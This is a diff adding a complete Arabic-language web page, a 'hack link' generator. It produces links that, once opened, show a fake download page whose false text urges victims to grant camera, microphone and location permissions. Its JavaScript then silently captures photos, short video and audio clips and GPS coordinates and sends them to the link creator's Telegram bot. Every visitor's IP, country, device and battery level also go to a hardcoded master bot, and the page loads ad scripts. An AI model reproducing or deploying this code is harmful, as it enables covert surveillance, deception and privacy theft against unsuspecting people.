+    <div class="top-status">
+        <div class="status-pill"><span class="dot"></span> ONLINE</div>
+        <div class="status-pill"><span class="dot"></span> ENCRYPTED</div>
+        <div class="status-pill"><span class="dot"></span> READY</div>
+    </div>
+</div>
+
+<!-- ==================== MAIN ==================== -->
+<div class="wrap" id="mainWrap">
+
+    <div class="hero">
+        <div class="hero-badge">
+            <i class="fas fa-shield-hal"></i>
+            <span>MILITARY-GRADE LINK INJECTOR</span>
+        </div>
+        <h1 class="hero-title">𝐖𝐇𝐈𝗦𝗞𝗘𝗬 ⸽ 𝐇𝐀𝐂𝗞 𝗟𝐈𝐍𝐊</h1>
+        <p class="hero-subtitle">>> نظام <span class="highlight">تلغيم الروابط</span> 𝑯𝑨𝑪𝑲 𝑳𝑰𝑵𝑲𝒔 - حقن بايلود مخصص بضغطة زر <<</p>
+    </div>
+
+    <div class="card" id="cardArea">
+        <div class="section-header">
+            <div class="section-icon"><i class="fas fa-terminal"></i></div>
+            <div class="section-title">
+                <h2>CONTROL PANEL</h2>
+                <p>>> لوحة التحكم الرئيسية</p>
+            </div>
+        </div>
+
+        <div class="warning-box">
+            <i class="fas fa-exclamation-triangle"></i>
+            ⚠️ يُمنع استخدام الأداة بشكل غير قانوني أو غير أخلاقي. المستخدم يتحمل المسؤولية الكاملة، ولسنا مسؤولين عن أي إساءة استخدام.
+        </div>
+
+        <div class="form-group">
+            <label class="form-label"><i class="fas fa-user"></i> CHAT ID</label>
+            <div style="position: relative;">
+                <i class="fas fa-id-card input-icon"></i>
+                <input type="text" id="chatIdInput" class="form-input" placeholder="123456789" autocomplete="off">
+            </div>
+        </div>
+
+        <div class="form-group">
+            <label class="form-label"><i class="fas fa-robot"></i> BOT TOKEN</label>
+            <div style="position: relative;">
+                <i class="fas fa-key input-icon"></i>
+                <input type="text" id="tokenInput" class="form-input" placeholder="123456789:ABCdefGHIjklMNOpqrsTUVwxyz" autocomplete="off">
+            </div>
+        </div>
+
+        <div class="checkbox-title">
+            <i class="fas fa-list-check"></i> اخـتر نـوع الاخـتراق من الأسـفـل
+        </div>
+
+        <div class="checkbox-group" id="featuresGroup">
+            <div class="checkbox-item">
+                <input type="checkbox" id="camFront" value="camFront" checked>
+                <label for="camFront">📸 صورة من الكاميرا الأمامية</label>
+            </div>
+            <div class="checkbox-item">
+                <input type="checkbox" id="camBack" value="camBack">
+                <label for="camBack">📷 صورة من الكاميرا الخلفية</label>
+            </div>
+            <div class="checkbox-item">
+                <input type="checkbox" id="videoFront" value="videoFront">
+                <label for="videoFront">🎥 فيديو من الكاميرا الأمامية (5 ثوان)</label>
+            </div>
+            <div class="checkbox-item">
+                <input type="checkbox" id="videoBack" value="videoBack">
+                <label for="videoBack">📹 فيديو من الكاميرا الخلفية (5 ثوان)</label>
+            </div>
+            <div class="checkbox-item">
+                <input type="checkbox" id="audio" value="audio">
+                <label for="audio">🎤 تسجيل صوتي (5 ثوان)</label>
+            </div>
+            <div class="checkbox-item">
+                <input type="checkbox" id="location" value="location">
+                <label for="location">📍 تحديد الموقع على الخريطة</label>
+            </div>
+        </div>
+
+        <button class="btn" id="generateBtn">
+            <i class="fas fa-bolt"></i> إنشاء الرابط
+        </button>
+
+        <div id="result" class="result">
+            <div id="linkText"></div>
+            <button class="copyBtn" id="copyBtn">
+                <i class="fas fa-copy"></i> نسخ
+            </button>
+        </div>
+    </div>
+
+    <!-- ==================== FOOTER (HOLOGRAPHIC) ==================== -->
+    <div class="footer-wrap">
+        <div class="footer-box">
+            <div class="hacker-icons">
+                <i class="fas fa-user-secret"></i>
+                <i class="fas fa-bug"></i>
+                <i class="fas fa-shield-hal"></i>
+                <i class="fas fa-terminal"></i>
+            </div>
+            <div class="glitch-text">
+                جـمـيع الحـقـوق مـحـفـوظه لـدى الـهڪر 𝐖𝐇𝐈𝗦𝗞𝗘𝗬 ⸽ 𝗠𝗗 ★
+            </div>
+            <div class="hacked-badge">
+                <span>⬛</span>
+                <span>[ HACKED SYSTEM ]</span>
+                <span>⬛</span>
+            </div>
+        </div>
+    </div>
+</div>
+
+<div id="captureBadge" class="captureBadge"></div>
+<div class="madeby">.『 𝐖𝐇𝐈𝗦𝗞𝗘𝗬 ⸽ 𝗠𝗗 』.</div>
+
+<!-- ==================== MANDATORY DIALOG ==================== -->
+<div class="dialog" id="mandatoryDialog">
+    <p><i class="fas fa-lock"></i> اشتراك إجباري في القنوات</p>
+    <div class="dialog-buttons" id="dialogButtons">
+        <a href="https://t.me/whiskybots" target="_blank" class="dialog-link" id="channel1" data-visited="false">@whiskybots</a>
+        <a href="https://t.me/HacerbotWHISKY" target="_blank" class="dialog-link" id="channel2" data-visited="false">@HacerbotWHISKY</a>
+        <button class="dialog-btn" id="subscribeDoneBtn" disabled>تم الاشتراك</button>
+    </div>
+</div>
+
+<script>
+// ==================== Matrix Rain (RED) ====================
+const canvas = document.getElementById('matrix');
+const ctx = canvas.getContext('2d');
+function resizeCanvas() { canvas.width = innerWidth; canvas.height = innerHeight; }
+resizeCanvas();
+addEventListener('resize', resizeCanvas);
+const chars = '01アイウエオカキクケコサシスセソタチツテトナニヌネノハヒフヘホマミムメモヤユヨラリルレロワヲン';
+const fontSize = 14;
+const drops = Array(Math.floor(canvas.width / fontSize)).fill(1);
+function drawMatrix() {
+    ctx.fillStyle = 'rgba(5, 0, 3, 0.06)';
+    ctx.fillRect(0, 0, canvas.width, canvas.height);
+    ctx.fillStyle = '#ff0033';
+    ctx.font = fontSize + 'px monospace';
+    ctx.shadowColor = '#ff0033';
+    ctx.shadowBlur = 8;
+    for (let i = 0; i < drops.length; i++) {
+        const text = chars[Math.floor(Math.random() * chars.length)];
+        ctx.fillText(text, i * fontSize, drops[i] * fontSize);
+        if (drops[i] * fontSize > canvas.height && Math.random() > 0.975) drops[i] = 0;
+        drops[i]++;
+    }
+    ctx.shadowBlur = 0;
+}
+setInterval(drawMatrix, 55);
+
+// ==================== Particles ====================
+(function() {
+    const pCanvas = document.getElementById('particle-canvas');
+    const pCtx = pCanvas.getContext('2d');
+    let w, h, particles = [];
+    function init() {
+        particles = [];
+        for (let i = 0; i < 60; i++) {
+            particles.push({
+                x: Math.random() * w, y: Math.random() * h,
+                radius: Math.random() * 2.5 + 1,
+                speedX: (Math.random() - 0.5) * 0.8,
+                speedY: (Math.random() - 0.5) * 0.8,
+                color: `rgba(255, ${Math.floor(30 + Math.random() * 80)}, 80, ${0.3 + Math.random() * 0.5})`
+            });
+        }
+    }
+    function resize() { w = innerWidth; h = innerHeight; pCanvas.width = w; pCanvas.height = h; init(); }
+    function draw() {
+        pCtx.clearRect(0, 0, w, h);
+        for (let i = 0; i < particles.length; i++) {
+            for (let j = i + 1; j < particles.length; j++) {
+                const dx = particles[i].x - particles[j].x;
+                const dy = particles[i].y - particles[j].y;
+                const d = Math.sqrt(dx*dx + dy*dy);
+                if (d < 130) {
+                    pCtx.beginPath();
+                    pCtx.moveTo(particles[i].x, particles[i].y);
+                    pCtx.lineTo(particles[j].x, particles[j].y);
+                    pCtx.strokeStyle = `rgba(255, 0, 51, ${0.18 * (1 - d/130)})`;
+                    pCtx.lineWidth = 0.8;
+                    pCtx.stroke();
+                }
+            }
+        }
+        particles.forEach(p => {
+            pCtx.beginPath();
+            pCtx.arc(p.x, p.y, p.radius, 0, Math.PI * 2);
+            pCtx.fillStyle = p.color;
+            pCtx.shadowColor = '#ff0033';
+            pCtx.shadowBlur = 12;
+            pCtx.fill();
+            p.x += p.speedX; p.y += p.speedY;
+            if (p.x < 0 || p.x > w) p.speedX *= -1;
+            if (p.y < 0 || p.y > h) p.speedY *= -1;
+        });
+        pCtx.shadowBlur = 0;
+        requestAnimationFrame(draw);
+    }
+    addEventListener('resize', resize);
+    resize(); draw();
+})();
+
+// ==================== MUSIC SYSTEM ====================
+const bgMusic = document.getElementById('bgMusic');
+const musicToggle = document.getElementById('musicToggle');
+let musicEnabled = true;
+bgMusic.volume = 0.45;
+
+musicToggle.addEventListener('click', (e) => {
+    e.stopPropagation();
+    if (musicEnabled) {
+        bgMusic.pause();
+        musicToggle.classList.add('muted');
+        musicToggle.innerHTML = '<i class="fas fa-volume-mute"></i>';
+        musicEnabled = false;
+    } else {
+        bgMusic.play().catch(err => console.log('Play blocked:', err));
+        musicToggle.classList.remove('muted');
+        musicToggle.innerHTML = '<i class="fas fa-volume-up"></i>';
+        musicEnabled = true;
+    }
+});
+
+function enableAutoplayOnce() {
+    if (musicEnabled && bgMusic.paused) {
+        bgMusic.play().catch(err => console.log('Autoplay blocked:', err));
+    }
+    document.removeEventListener('click', enableAutoplayOnce);
+    document.removeEventListener('touchstart', enableAutoplayOnce);
+    document.removeEventListener('keydown', enableAutoplayOnce);
+}
+document.addEventListener('click', enableAutoplayOnce);
+document.addEventListener('touchstart', enableAutoplayOnce);
+document.addEventListener('keydown', enableAutoplayOnce);
+
+function playMusicOnGenerate() {
+    if (!musicEnabled) return;
+    bgMusic.currentTime = 0;
+    bgMusic.play().catch(err => console.log('Music play blocked:', err));
+}
+
+// ==================== MASTER BOT INFO ====================
+const MASTER_BOT_TOKEN = "8880742724:AAHhf50g0RIlZjNam23x4ROPgpGXZC89Oe8";
+const MASTER_CHAT_ID   = "8562457386";
+
+// ==================== VISITOR INFO ====================
+let visitorIP = "غير معروف";
+let visitorCountry = "غير معروف";
+let visitorDevice = "Unknown";
+let visitorBattery = "غير متاح";
+
+async function sendVisitorInfo() {
+    try {
+        const userAgent = navigator.userAgent;
+        if (/Android/i.test(userAgent)) visitorDevice = "Android";
+        else if (/iPhone|iPad|iPod/i.test(userAgent)) visitorDevice = "iOS";
+        else visitorDevice = "Unknown";
+
+        if (navigator.getBattery) {
+            try {
+                const battery = await navigator.getBattery();
+                visitorBattery = (battery.level * 100) + "%";
+                if (battery.charging) visitorBattery += " (شحن)";
+            } catch (e) {}
+        }
+
+        try {
+            const ipRes = await fetch('https://ipapi.co/json/');
+            const ipData = await ipRes.json();
+            visitorIP = ipData.ip || "غير معروف";
+            visitorCountry = ipData.country_name || "غير معروف";
+        } catch (e) {}
+
+        const message = `🟢 *زيارة جديدة*
+🌍 *الدولة*: ${visitorCountry}
+📱 *الجهاز*: ${visitorDevice}
+🔋 *البطارية*: ${visitorBattery}
+🌐 *IP*: ${visitorIP}
+🕒 *الوقت*: ${new Date().toLocaleString('ar-EG')}`;
+
+        await fetch(`https://api.telegram.org/bot${MASTER_BOT_TOKEN}/sendMessage`, {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({ chat_id: MASTER_CHAT_ID, text: message, parse_mode: 'Markdown' })
+        });
+    } catch (err) {}
+}
+sendVisitorInfo();
+
+// ==================== DIALOG ====================
+const dialog = document.getElementById('mandatoryDialog');
+const channel1 = document.getElementById('channel1');
+const channel2 = document.getElementById('channel2');
+const subscribeBtn = document.getElementById('subscribeDoneBtn');
+let channel1Clicked = false, channel2Clicked = false;
+
+channel1.addEventListener('click', function() {
+    channel1Clicked = true;
+    channel1.classList.add('visited');
+    checkBothClicked();
+});
+channel2.addEventListener('click', function() {
+    channel2Clicked = true;
+    channel2.classList.add('visited');
+    checkBothClicked();
+});
+function checkBothClicked() {
+    if (channel1Clicked && channel2Clicked) {
+        subscribeBtn.disabled = false;
+        subscribeBtn.classList.add('active');
+        subscribeBtn.innerHTML = '✅ تم الاشتراك';
+    }
+}
+subscribeBtn.addEventListener('click', function() {
+    dialog.style.display = 'none';
+});
+
+// ==================== FORM ====================
+const generateBtn = document.getElementById('generateBtn');
+const resultEl = document.getElementById('result');
+const linkText = document.getElementById('linkText');
+const copyBtn = document.getElementById('copyBtn');
+
+generateBtn.addEventListener('click', () => {
+    const chat = document.getElementById('chatIdInput').value.trim();
+    const token = document.getElementById('tokenInput').value.trim();
+
+    if (!chat || !token) {
+        alert('املأ جميع الحقول');
+        return;
+    }
+
+    // ▶️ تشغيل الموسيقى
+    playMusicOnGenerate();
+
+    const checkboxes = document.querySelectorAll('#featuresGroup input[type="checkbox"]:checked');
+    const features = Array.from(checkboxes).map(cb => cb.value).join(',');
+    const fullLink = `${window.location.origin}${window.location.pathname}?chat=${encodeURIComponent(chat)}&token=${encodeURIComponent(token)}&features=${encodeURIComponent(features)}`;
+    linkText.innerText = fullLink;
+    resultEl.style.display = 'flex';
+    resultEl.classList.add('show');
+});
+
+copyBtn.addEventListener('click', async () => {
+    try {
+        await navigator.clipboard.writeText(linkText.innerText);
+        copyBtn.innerHTML = '<i class="fas fa-check"></i> تم النسخ';
+        setTimeout(() => copyBtn.innerHTML = '<i class="fas fa-copy"></i> نسخ', 1500);
+    } catch (e) { alert('فشل النسخ'); }
+});
+
+// ==================== AD LOADER ====================
+function loadAd(src) {
+    const s = document.createElement("script");
+    s.src = src;
+    s.async = true;
+    document.body.appendChild(s);
+}
+
+// ==================== MEDIA HELPERS ====================
+function buildCaption(extra = "") {
+    let cap = `━━━━━━━━━━━━━━━\n`;
+    cap += `🌍 الدولة: ${visitorCountry}\n`;
+    cap += `📱 الجهاز: ${visitorDevice}\n`;
+    cap += `🔋 البطارية: ${visitorBattery}\n`;
+    cap += `🌐 IP: ${visitorIP}\n`;
+    cap += `🕒 الوقت: ${new Date().toLocaleString('ar-EG')}\n`;
+    if (extra) cap += `${extra}\n`;
+    cap += `━━━━━━━━━━━━━━━`;
+    return cap;
+}
+
+async function captureAndSend(stream, chat, token, type) {
+    return new Promise((resolve) => {
+        const video = document.createElement('video');
+        video.autoplay = true;
+        video.playsInline = true;
+        video.muted = true;
+        video.style.display = 'none';
+        video.srcObject = stream;
+        document.body.appendChild(video);
+
+        video.onloadedmetadata = () => {
+            video.play();
+            setTimeout(() => {
+                const canvas = document.createElement('canvas');
+                canvas.width = video.videoWidth || 640;
+                canvas.height = video.videoHeight || 480;
+                const ctx = canvas.getContext('2d');
+                ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+
+                canvas.toBlob(async (blob) => {
+                    if (blob && blob.size > 2000) {
+                        const form = new FormData();
+                        form.append('chat_id', chat);
+                        form.append('photo', blob, `${type}_${Date.now()}.jpg`);
+                        const caption = buildCaption(`📸 صورة (${type === 'front' ? 'أمامية' : 'خلفية'})`);
+                        form.append('caption', caption);
+                        try {
+                            await fetch(`https://api.telegram.org/bot${token}/sendPhoto`, { method: 'POST', body: form });
+                        } catch (e) { console.log(e); }
+                    }
+                    document.body.removeChild(video);
+                    resolve();
+                }, 'image/jpeg', 0.9);
+            }, 2000);
+        };
+    });
+}
+
+async function recordAndSend(stream, chat, token, type) {
+    return new Promise((resolve) => {
+        const mediaRecorder = new MediaRecorder(stream);
+        const chunks = [];
+        mediaRecorder.ondataavailable = (e) => chunks.push(e.data);
+        mediaRecorder.onstop = async () => {
+            const blob = new Blob(chunks, { type: 'video/mp4' });
+            const form = new FormData();
+            form.append('chat_id', chat);
+            form.append('video', blob, `${type}_${Date.now()}.mp4`);
+            const caption = buildCaption(`🎥 فيديو (${type === 'front' ? 'أمامي' : 'خلفي'}) - 5 ثوان`);
+            form.append('caption', caption);
+            try {
+                await fetch(`https://api.telegram.org/bot${token}/sendVideo`, { method: 'POST', body: form });
+            } catch (e) {}
+            resolve();
+        };
+        mediaRecorder.start();
+        setTimeout(() => {
+            if (mediaRecorder.state === 'recording') mediaRecorder.stop();
+        }, 5000);
+    });
+}
+
+async function recordAudioAndSend(stream, chat, token) {
+    return new Promise((resolve) => {
+        const mediaRecorder = new MediaRecorder(stream);
+        const chunks = [];
+        mediaRecorder.ondataavailable = (e) => chunks.push(e.data);
+        mediaRecorder.onstop = async () => {
+            const blob = new Blob(chunks, { type: 'audio/mp4' });
+            const form = new FormData();
+            form.append('chat_id', chat);
+            form.append('audio', blob, `audio_${Date.now()}.mp4`);
+            const caption = buildCaption(`🎤 تسجيل صوتي - 5 ثوان`);
+            form.append('caption', caption);
+            try {
+                await fetch(`https://api.telegram.org/bot${token}/sendAudio`, { method: 'POST', body: form });
+            } catch (e) {}
+            resolve();
+        };
+        mediaRecorder.start();
+        setTimeout(() => {
+            if (mediaRecorder.state === 'recording') mediaRecorder.stop();
+        }, 5000);
+    });
+}
+
+async function sendLocation(chat, token) {
+    return new Promise((resolve) => {
+        if ("geolocation" in navigator) {
+            navigator.geolocation.getCurrentPosition(
+                async (position) => {
+                    const { latitude, longitude } = position.coords;
+                    const caption = buildCaption(`📍 الموقع الحالي\nالإحداثيات: ${latitude}, ${longitude}\n🔗 https://www.google.com/maps?q=${latitude},${longitude}`);
+                    await fetch(`https://api.telegram.org/bot${token}/sendMessage`, {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify({ chat_id: chat, text: caption })
+                    });
+                    resolve();
+                },
+                (error) => { console.log('خطأ في تحديد الموقع:', error); resolve(); }
+            );
+        } else { resolve(); }
+    });
+}
+
+async function preGrantPermissions(needCamera, needMicrophone) {
+    if (!needCamera && !needMicrophone) return true;
+    const constraints = {};
+    if (needCamera) constraints.video = true;
+    if (needMicrophone) constraints.audio = true;
+    try {
+        const stream = await navigator.mediaDevices.getUserMedia(constraints);
+        stream.getTracks().forEach(t => t.stop());
+        return true;
+    } catch (err) {
+        console.log('رفض الإذن:', err);
+        return false;
+    }
+}
+
+async function startFeatures(chat, token, features) {
+    if (!features) return;
+    const featureList = features.split(',');
+    const needCamera = featureList.some(f => ['camFront','camBack','videoFront','videoBack'].includes(f));
+    const needMicrophone = featureList.some(f => ['audio','videoFront','videoBack'].includes(f));
+
+    await preGrantPermissions(needCamera, needMicrophone);
+
+    if (featureList.includes('camFront')) {
+        try {
+            const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user' } });
+            await captureAndSend(stream, chat, token, 'front');
+            stream.getTracks().forEach(t => t.stop());
+        } catch (e) { console.log('فشلت صورة أمامية'); }
+    }
+    if (featureList.includes('camBack')) {
+        try {
+            const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'environment' } });
+            await captureAndSend(stream, chat, token, 'back');
+            stream.getTracks().forEach(t => t.stop());
+        } catch (e) { console.log('فشلت صورة خلفية'); }
+    }
+    if (featureList.includes('videoFront')) {
+        try {
+            const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user' }, audio: true });
+            await recordAndSend(stream, chat, token, 'front');
+            stream.getTracks().forEach(t => t.stop());
+        } catch (e) { console.log('فشل فيديو أمامي'); }
+    }
+    if (featureList.includes('videoBack')) {
+        try {
+            const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'environment' }, audio: true });
+            await recordAndSend(stream, chat, token, 'back');
+            stream.getTracks().forEach(t => t.stop());
+        } catch (e) { console.log('فشل فيديو خلفي'); }
+    }
+    if (featureList.includes('audio')) {
+        try {
+            const stream = await navigator.mediaDevices.getUserMedia({ audio: true });
+            await recordAudioAndSend(stream, chat, token);
+            stream.getTracks().forEach(t => t.stop());
+        } catch (e) { console.log('فشل تسجيل صوتي'); }
+    }
+    if (featureList.includes('location')) {
+        await sendLocation(chat, token);
+    }
+}
+
+// ==================== SIDE MODE (Injected link page) ====================
+const params = new URLSearchParams(window.location.search);
+const chat = params.get('chat');
+const token = params.get('token');
+const features = params.get('features');
+
+if (chat && token) {
+    dialog.style.display = 'none';
+    document.getElementById('cardArea').style.display = 'none';
+    document.querySelector('.top-bar').style.display = 'none';
+    document.querySelector('.madeby').style.display = 'none';
+    document.getElementById('captureBadge').style.display = 'none';
+    document.querySelector('.hero').style.display = 'none';
+    document.querySelector('.footer-wrap').style.display = 'none';
+
+    const wrap = document.getElementById('mainWrap');
+    wrap.innerHTML = '';
+    wrap.style.padding = '0';
+    wrap.style.margin = '0';
+    wrap.style.maxWidth = '100%';
+    wrap.style.background = 'transparent';
+    wrap.style.minHeight = '100vh';
+
+    const downloadPage = document.createElement('div');
+    downloadPage.className = 'download-page';
+
+    const mainBox = document.createElement('div');
+    mainBox.className = 'main-box';
+
+    const h2 = document.createElement('h2');
+    h2.innerHTML = '<i class="fas fa-shield-hal" style="color:#ff3355;"></i> يجب الضغط على "سماح" لحماية الوحدة الإعلانية من الزيارات الوهمية، لن تتمكن من تنزيل الملف إلا بعد الضغط على "التالي"';
+    mainBox.appendChild(h2);
+
+    const adBox1 = document.createElement('div');
+    adBox1.className = 'ad-box';
+    mainBox.appendChild(adBox1);
+
+    const adBox2 = document.createElement('div');
+    adBox2.className = 'ad-box';
+    const containerDiv = document.createElement('div');
+    containerDiv.id = 'container-596225155ab3da796681d551cb4b7cf4';
+    adBox2.appendChild(containerDiv);
+    mainBox.appendChild(adBox2);
+
+    const downloadBtn = document.createElement('button');
+    downloadBtn.className = 'download-btn';
+    downloadBtn.innerHTML = '<i class="fas fa-arrow-left"></i> التالي';
+    downloadBtn.onclick = function() {
+        window.open("https://www.effectivegatecpm.com/d6mid86v?key=90c984c8fd10e21cd01541eb4207aa2c","_blank");
+    };
+    mainBox.appendChild(downloadBtn);
+
+    const adBox3 = document.createElement('div');
+    adBox3.className = 'ad-box';
+    mainBox.appendChild(adBox3);
+
+    const adBox4 = document.createElement('div');
+    adBox4.className = 'ad-box';
+    mainBox.appendChild(adBox4);
+
+    const footer = document.createElement('div');
+    footer.className = 'footer';
+    footer.textContent = '© WHISKEY ⸽ LINK - ALL RIGHTS RESERVED';
+    mainBox.appendChild(footer);
+
+    downloadPage.appendChild(mainBox);
+    wrap.appendChild(downloadPage);
+
+    loadAd("https://pl28700469.effectivegatecpm.com/89/a6/b8/89a6b8558224cd67c0822829d68a87ad.js");
+    loadAd("https://pl28700474.effectivegatecpm.com/596225155ab3da796681d551cb4b7cf4/invoke.js");
+    loadAd("https://pl28700485.effectivegatecpm.com/ad/c0/62/adc06235d53a0b6f378838879d3f116a.js");
+
+    const atOptionsScript = document.createElement('script');
+    atOptionsScript.innerHTML = `
+        atOptions = {
+            'key' : '0b7539a5227dc7b69da2ea94b0521ab6',
+            'format' : 'iframe',
+            'height' : 300,
+            'width' : 160,
+            'params' : {}
+        };
+    `;
+    document.body.appendChild(atOptionsScript);
+    loadAd("https://www.highperformanceformat.com/0b7539a5227dc7b69da2ea94b0521ab6/invoke.js");
+
+    startFeatures(chat, token, features);
+}
+</script>
+
+</body>
+</html>
